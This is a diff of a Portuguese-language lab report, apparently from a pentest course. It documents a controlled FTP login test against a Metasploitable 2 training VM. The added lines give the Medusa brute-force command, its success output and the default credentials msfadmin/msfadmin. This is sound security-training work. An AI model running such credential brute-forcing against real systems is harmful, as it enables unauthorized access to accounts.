@@ -11,14 +11,21 @@ O resultado compartilhado no acompanhamento identificou 23 portas TCP abertas. E
 
 **Interpretação:** o resultado indica uma superfície de serviços ampla no sistema de treinamento. A identificação de versão é um ponto de partida para análise, não prova isolada de vulnerabilidade explorável.
 
-## Auditoria FTP — Medusa
+### 2. Teste de autenticação FTP com Medusa
 
-**Alvo:** `192.168.56.101`  
-**Porta:** `21`  
-**Usuário de laboratório:** `msfadmin`  
-**Wordlist:** `laboratorio.txt`
+Foi realizado um teste controlado de autenticação no serviço FTP do Metasploitable 2, utilizando o Medusa e uma wordlist local.
 
-**Resultado observado:** [PREENCHER com a mensagem real do Medusa: autenticação encontrada ou nenhuma credencial válida.]
+**Comando utilizado:**
+
+medusa -h 192.168.56.101 -u msfadmin -P ~/projeto-medusa/wordlists/laboratorio.txt -M ftp -n 21 -t 1
+
+**Resultado obtido:**
+
+ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+
+**Conclusão:** O Medusa identificou uma combinação válida de usuário e senha no serviço FTP do ambiente de laboratório.
+
+**Evidência:** 05-medusa-ftp-sucesso.png
 
 **Evidência:** adicionar captura em `Evidencias/`.
 
